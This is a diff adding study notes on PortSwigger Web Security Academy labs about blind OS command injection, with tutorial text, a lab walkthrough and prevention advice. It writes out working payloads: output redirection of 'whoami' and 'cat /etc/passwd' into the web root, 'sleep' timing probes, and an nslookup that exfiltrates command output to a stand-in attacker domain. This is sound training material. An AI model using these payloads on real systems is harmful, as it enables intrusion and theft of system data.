@@ -198,21 +198,98 @@ Purpose: This video shows the lab solution of "Blind OS command injection with t
 
 ### Exploiting blind OS command injection by redirecting output
 
+You can redirect the ouput from the injected command into a file within the web root that you can then retrieve using the browser. For example, if the application serves static resources from the filesystem localtion `/var/www/static`, then you can submit the following input:
+
+```
+& whoami > /var/www/static/whoami.txt &
+```
+The `>` character sends the output from the `whoami` command to the specified file. You can then use the browser to fetch `https://vulnerable-website.com/whoami.txt` to retrieve the file, and view the output from the injected command.
+
 ### Lab: Blind OS command injection with output redirection
+
+This lab contains a blind OS command injection vulnerability in the feedback function.
+
+The application executes a shell command containing the user-supplied details. The output from the command is not returned in the response. However, you can use output redirection to capture the output from the command. There is a writable folder at:
+
+```
+/var/www/images/
+```
 
 <details>
 <summary>Lab details, screenshots & walkthrough 0.3</summary>
 
+The application serves the images for the product catalog from this location. You can redirect the output from the injected command to a file in this folder, and then use the image loading URL to retrieve the contents of the file.
+
+To solve the lab, execute the `whoami` command and retrieve the output.
 
 **Screenshots:**
 
+![Feedback page](images/lab-0.3-blind-output-redirection/01-feedback-page.png)
+
+![Burp Suite — normal feedback submit](images/lab-0.3-blind-output-redirection/02-burp-normal-feedback-submit.png)
+
+![Burp Suite — test injection with sleep 10](images/lab-0.3-blind-output-redirection/03-test-injection-sleep-10.png)
+
+![Burp Suite — test injection sleep 10 v2](images/lab-0.3-blind-output-redirection/04-test-injection-sleep-10-v2.png)
+
+![Burp Suite — response 10 sec delay](images/lab-0.3-blind-output-redirection/05-response-10-sec-delay.png)
+
+![Burp Suite — GET existing image 21.jpg to find path](images/lab-0.3-blind-output-redirection/06-injection-whoami-redirect.png)
+
+![Burp Suite — inject whoami redirect to imoon07.txt](images/lab-0.3-blind-output-redirection/07-get-redirected-output-whoami.png)
+
+![Browser — GET imoon07.txt returns whoami output](images/lab-0.3-blind-output-redirection/08-injection-cat-etc-passwd-redirect.png)
+
+![Burp Suite — inject cat /etc/passwd redirect to imoon07.txt](images/lab-0.3-blind-output-redirection/09-get-redirected-etc-passwd.png)
+
+![Browser — GET imoon07.txt returns full passwd](images/lab-0.3-blind-output-redirection/10-lab-solved.png)
+
+![Burp Suite — whoami request detail](images/lab-0.3-blind-output-redirection/11-burp-whoami-request.png)
+
+![Burp Suite — cat /etc/passwd request detail](images/lab-0.3-blind-output-redirection/12-burp-cat-etc-passwd-request.png)
+
+![Lab solved confirmation](images/lab-0.3-blind-output-redirection/13-lab-solved-confirmation.png)
+
 ##### Tutorial
 
+1. Open feedback page, submit normally — intercept in Burp: `POST /feedback/submit`
+2. Confirm blind RCE with time delay: `email=test@test.com||sleep 10||` — 10.232s delay
+3. Find writable path: use Repeater to GET `/image?filename=21.jpg` — confirms `/var/www/images/` accessible via image endpoint
+4. Inject whoami output redirection: `email=test@portswigger.com||whoami>/var/www/images/imoon07.txt||`
+5. Retrieve output: `GET /image?filename=imoon07.txt` → returns `peter-rSjPiz`
+6. Inject cat /etc/passwd redirection: `email=test@portswigger.com||cat /etc/passwd>/var/www/images/imoon07.txt||`
+7. Retrieve: `GET /image?filename=imoon07.txt` → full `/etc/passwd` output
+8. Submit `peter-rSjPiz` as answer to complete lab
+
 ##### Reference
+
+<details>
+<summary>6. Command Injection - Lab #3 Blind OS command injection with output redirection — Rana Khalil </summary>
+
+Video: https://www.youtube.com/watch?v=4Wl9Ap8cmqQ
+Purpose: In this video, we cover Lab #3 in the Command Injection module of the Web Security Academy. This lab contains a blind OS command injection vulnerability in the feedback function. The application executes a shell command containing the user-supplied details. The output from the command is not returned in the response. However, you can use output redirection to capture the output from the command. There is a writable folder at: /var/www/images/.
+
+</details>
+
+<details>
+<summary>7. Blind OS Command Injection, with output redirection — Michael Sommer</summary>
+
+Platform: YouTube
+Video: https://www.youtube.com/watch?v=Cocf02tBZak
+Purpose: This video shows the lab solution of "Blind OS command injection with output redirection" from Web Security Academy (Portswigger)
+
+</details>
 
 </details>
 
 ### Exploiting blind OS command injection using out-of-band (OAST) techniques
+
+You can use an injected command that will trigger an out-of-band network interaction with a system that you control, using OAST techniques. For example:
+
+```
+& nslookup kgji2ohoyw.web-attacker.com &
+```
+This payload uses the `nslookup` command to cause a DNS lookup for the specified domain. Then attacker can monitor to see if the lookup happens, to confirm if the command was successfully injected.
 
 ### Lab: Blind OS command injection with out-of-band interaction
 
@@ -252,6 +329,19 @@ Purpose: Video solution of "Blind OS command injection with out-of-band interact
 </details>
 
 </details>
+
+### Exploiting blind OS command injection using out-of-band (OAST) techniques - Continued 
+
+The out-of-band channel provides an easy way to exfiltrate the output from injected commands:
+
+```
+& nslookup `whoami`.kgji2ohoyw.web-attacker.com &
+```
+This causes a DNS lookup to the attacker's domain containing the result of the `whoami` command:
+
+```
+wwwuser.kgji2ohoyw.web-attacker.com
+```
 
 ### Lab: Blind OS command injection with out-of-band data exfiltration
 
@@ -294,7 +384,38 @@ Purpose: Video solution of "Blind OS command injection with out-of-band data exf
 
 ## Ways of injecting OS commands
 
+You can use a number of shell metacharacters to perform OS command injection attacks. A number of characters function as command separators, allowing commands to be chained together. The following command separators work on both Windows and Unix-based systems:
+
+- `&`
+- `&&`
+- `|`
+- `||`
+
+The following command separators work only on Unix-based systems:
+
+- `;`
+- Newline (`0x0a` or `\n`)
+
+On Unix-based systems, you can also use backticks or the dollar character to perform inline execution of an injected command within the original command:
+
+- `` injected command ``
+- `$(injected command)
+
+The different shell metacharacters have subtly different behaviours that might change whether they work in certain situations. This could impact whether they allow in-band retrieval of command output or are useful only for blind exploitation.
+
+Sometimes, the input that you control appears within quotation marks in the original command. In this situation, you need to terminate the quoted context (using `"` or `'`) before using suitable shell metacharacters to inject a new command.
+
 ## How to prevent OS command injection attacks
+
+The most effective way to prevent OS command injection vulnerabilities is to never call out to OS commands from application-layer code. In almost all cases, there are different ways to implement the required functionality using safer platform APIs.
+
+If you have to call out to OS commands with user-supplied input, then you must perform strong input validation. Some examples of effective validation include:
+
+- Validating against a whitelist of permitted values.
+- Validating that the input is a number.
+- Validating that the input contains only alphanumeric characters, no other syntax or whitespace.
+
+Never attempt to sanitize input by escaping shell metacharacters. In practice, this is just to error-prone and vulnerable to being bypassed by a skilled attacker.
 
 ## Well done! You've completed OS Command Injection.
 
